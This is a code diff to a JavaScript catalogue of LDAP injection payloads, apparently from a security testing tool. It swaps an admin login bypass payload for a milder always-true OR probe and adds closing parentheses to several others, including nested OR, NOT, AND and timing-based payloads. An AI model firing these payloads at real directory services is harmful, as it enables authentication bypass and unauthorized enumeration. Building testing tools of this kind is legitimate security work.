@@ -38,10 +38,10 @@ const payloads = {
       explanation: 'Works only where the LDAP library stops reading at a null byte. The %00 must be decoded by the web server.'
     },
     {
-      name: 'OR-based admin login',
-      description: 'Authenticate as admin without knowing password',
-      payload: `*)(|(password=*`,
-      explanation: 'Constructs a filter that authenticates any user whose password attribute exists.',
+      name: 'Extra OR condition',
+      description: 'Add a condition that is always true',
+      payload: `*)(|(objectClass=*)`,
+      explanation: 'Checks whether you can add an OR to the filter. A password check after it still applies.'
     },
     {
       name: 'Close and inject',
@@ -120,7 +120,7 @@ const payloads = {
       name: 'Differential timing test',
       warning: HEAVY,
       description: 'Large search for timing-based detection',
-      payload: `*)(cn=*)(|(cn=a)(cn=b)(cn=c)(cn=d)(cn=e)(cn=f`,
+      payload: `*)(cn=*)(|(cn=a)(cn=b)(cn=c)(cn=d)(cn=e)(cn=f)`,
       explanation: 'Larger filter triggers more processing — measurable timing difference in blind scenarios.',
     },
   ],
@@ -129,19 +129,19 @@ const payloads = {
     {
       name: 'Nested filter injection',
       description: 'Inject nested OR filter',
-      payload: `*)(|(objectClass=*`,
+      payload: `*)(|(objectClass=*)`,
       explanation: 'Injects a nested OR filter to expand the result set.',
     },
     {
       name: 'NOT operator injection',
       description: 'Inject NOT condition to exclude results',
-      payload: `*)(!(objectClass=inetOrgPerson`,
+      payload: `*)(!(objectClass=inetOrgPerson)`,
       explanation: 'NOT operator narrows results — useful for verifying injection and enumeration.',
     },
     {
       name: 'AND filter injection',
       description: 'Inject AND condition',
-      payload: `admin)(&(objectClass=*`,
+      payload: `admin)(&(objectClass=*)`,
       explanation: 'Adds an AND condition that evaluates to true for all entries.',
     },
     {
